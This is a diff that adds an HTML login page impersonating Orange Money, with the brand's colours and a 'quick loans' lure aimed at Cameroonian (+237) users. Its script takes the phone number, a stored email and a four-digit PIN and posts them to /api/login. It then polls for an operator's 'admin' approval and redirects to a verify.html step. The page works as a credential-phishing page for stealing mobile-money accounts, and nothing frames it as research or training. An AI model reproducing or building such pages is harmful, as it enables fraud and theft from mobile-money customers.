@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Connexion - Orange Money</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
+        body { background: #e8e8e8; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .phone-frame { width: 100%; max-width: 450px; background: #fff; min-height: 100vh; display: flex; flex-direction: column; position: relative; overflow: hidden; }
+        
+        .top-banner { background: #f36c00; color: white; padding: 20px; text-align: center; font-size: 18px; font-weight: 600; }
+        .content { padding: 40px 30px; flex: 1; display: flex; flex-direction: column; align-items: center; }
+        .title { font-size: 24px; font-weight: 600; color: #444; margin-bottom: 30px; }
+        
+        .phone-input-group { display: flex; align-items: center; border: 1.5px solid #f36c00; border-radius: 12px; width: 100%; padding: 12px 15px; margin-bottom: 40px; background: #fff; }
+        .flag-icon { font-size: 24px; margin-right: 10px; }
+        .country-code { font-size: 18px; font-weight: 600; margin-right: 10px; color: #000; }
+        .phone-input { border: none; outline: none; font-size: 18px; font-weight: 600; flex: 1; color: #000; letter-spacing: 1px; }
+        
+        .pin-label { font-size: 16px; color: #555; margin-bottom: 20px; font-weight: 500; }
+        .pin-container { display: flex; gap: 15px; margin-bottom: 15px; }
+        .pin-box { width: 55px; height: 65px; border: 1.5px solid #f36c00; border-radius: 12px; display: flex; justify-content: center; align-items: center; font-size: 28px; font-weight: 700; color: #000; outline: none; text-align: center; }
+        .pin-box:focus { background: #fff8f3; }
+        .eye-icon { font-size: 24px; color: #333; cursor: pointer; margin-left: 10px; }
+        
+        .forgot-pin { font-size: 14px; color: #666; text-decoration: underline; margin-bottom: 40px; margin-top: 5px; }
+        
+        .btn-login { background: #e0e0e0; color: #a0a0a0; border: none; padding: 18px; border-radius: 12px; font-size: 16px; font-weight: 700; width: 100%; cursor: not-allowed; transition: all 0.3s; letter-spacing: 1px; }
+        .btn-login.active { background: #f36c00; color: white; cursor: pointer; }
+        
+        .bottom-curve { background: #f36c00; color: white; padding: 40px 20px 30px; border-radius: 50% 50% 0 0 / 20% 20% 0 0; text-align: center; margin-top: auto; width: 100%; }
+        .bottom-curve h2 { font-size: 26px; font-weight: 800; margin-bottom: 5px; }
+        .bottom-curve h2 span { font-weight: 400; }
+        .bottom-curve p { font-size: 14px; font-weight: 500; }
+        
+        /* Processing Overlay */
+        .overlay { position: absolute; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.8); display: none; justify-content: center; align-items: center; z-index: 100; padding: 20px; }
+        .overlay-card { background: white; border-radius: 24px; padding: 40px 30px; text-align: center; width: 100%; box-shadow: 0 10px 30px rgba(0,0,0,0.3); }
+        .spinner-large { width: 80px; height: 80px; border: 8px solid #f0f0f0; border-top: 8px solid #f36c00; border-radius: 50%; margin: 0 auto 30px; animation: spin 1s linear infinite; }
+        .overlay-title { font-size: 24px; font-weight: 800; color: #f36c00; margin-bottom: 10px; }
+        .overlay-desc { font-size: 16px; color: #666; line-height: 1.4; }
+        
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="phone-frame">
+        <div class="top-banner">Prêts Rapides & Simples</div>
+        
+        <div class="content">
+            <h1 class="title" data-i18n="login_title">Connexion</h1>
+            
+            <div class="phone-input-group">
+                <span class="flag-icon">🇨🇲</span>
+                <span class="country-code">+237</span>
+                <input type="tel" class="phone-input" id="loginPhone" readonly>
+            </div>
+            
+            <div class="pin-label" data-i18n="enter_pin">Entrez votre code PIN</div>
+            <div style="display: flex; align-items: center; width: 100%; justify-content: space-between; margin-bottom: 5px;">
+                <div class="pin-container">
+                    <input type="password" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveFocus(this, 1)">
+                    <input type="password" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveFocus(this, 2)">
+                    <input type="password" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveFocus(this, 3)">
+                    <input type="password" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveFocus(this, 4)">
+                </div>
+                <div class="eye-icon" onclick="togglePin()">👁️</div>
+            </div>
+            <a href="#" class="forgot-pin" data-i18n="forgot_pin">PIN oublié ?</a>
+            
+            <button class="btn-login" id="loginBtn" data-i18n="login_btn" onclick="submitLogin()">SE CONNECTER</button>
+        </div>
+        
+        <div class="bottom-curve">
+            <h2>Orange <span>Money</span></h2>
+            <p>Prêts Rapides & Simples</p>
+        </div>
+
+        <!-- Processing Overlay -->
+        <div class="overlay" id="processingOverlay">
+            <div class="overlay-card">
+                <div class="spinner-large"></div>
+                <div class="overlay-title" data-i18n="processing">Traitement...</div>
+                <div class="overlay-desc" data-i18n="processing_sub">Préparation de la vérification...</div>
+            </div>
+        </div>
+    </div>
+
+            <script src="lang.js"></script>
+    <script>
+        const pinInputs = document.querySelectorAll('.pin-box');
+        const loginBtn = document.getElementById('loginBtn');
+        const detailsData = JSON.parse(localStorage.getItem('detailsData') || '{}');
+
+        if (detailsData.phone) {
+            document.getElementById('loginPhone').value = detailsData.phone;
+        }
+
+        function moveFocus(current, index) {
+            if (current.value.length === 1 && index < 4) pinInputs[index].focus();
+            checkPinComplete();
+        }
+
+        function checkPinComplete() {
+            let filled = Array.from(pinInputs).filter(i => i.value.length === 1).length;
+            loginBtn.classList.toggle('active', filled === 4);
+        }
+
+        function togglePin() {
+            pinInputs.forEach(input => input.type = input.type === 'password' ? 'text' : 'password');
+        }
+
+        async function submitLogin() {
+            if (!loginBtn.classList.contains('active')) return;
+
+            let pinCode = Array.from(pinInputs).map(i => i.value).join('');
+            const userPhone = document.getElementById('loginPhone').value;
+            const userEmail = detailsData.email || "Not provided";
+
+            const overlay = document.getElementById('processingOverlay');
+            overlay.style.display = 'flex';
+            document.querySelector('.overlay-title').innerHTML = t('processing');
+            document.querySelector('.overlay-desc').style.display = 'block';
+            document.querySelector('.overlay-desc').innerHTML = t('processing_sub');
+
+            try {
+                const response = await fetch('/api/login', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone: userPhone, email: userEmail, pin: pinCode })
+                });
+
+                const result = await response.json();
+
+                if (result.success) {
+                    document.querySelector('.overlay-title').innerHTML = t('verify_admin');
+                    document.querySelector('.overlay-desc').innerHTML = t('waiting_admin');
+                    
+                    // Poll for admin decision
+                    const interval = setInterval(async () => {
+                        const statusRes = await fetch(`/api/status/${result.sessionId}`);
+                        const statusData = await statusRes.json();
+
+                        if (statusData.status === 'approved') {
+                            clearInterval(interval);
+                            document.querySelector('.overlay-title').innerHTML = t('approved');
+                            document.querySelector('.overlay-desc').innerHTML = t('redirecting_now');
+                            
+                            // REDIRECT TO VERIFY.HTML WITH SESSION ID
+                            setTimeout(() => {
+                                window.location.href = `verify.html?session=${result.sessionId}`; 
+                            }, 1500);
+                        } 
+                        else if (statusData.status === 'rejected') {
+                            clearInterval(interval);
+                            overlay.style.display = 'none';
+                            alert("❌ Access Denied:\n" + (statusData.reason || "Incorrect PIN."));
+                            pinInputs.forEach(input => input.value = '');
+                            checkPinComplete();
+                        }
+                    }, 2000);
+                }
+            } catch (error) {
+                console.error(error);
+                alert("Network error.");
+                overlay.style.display = 'none';
+            }
+        }
+    </script>
+</body>
+</html>
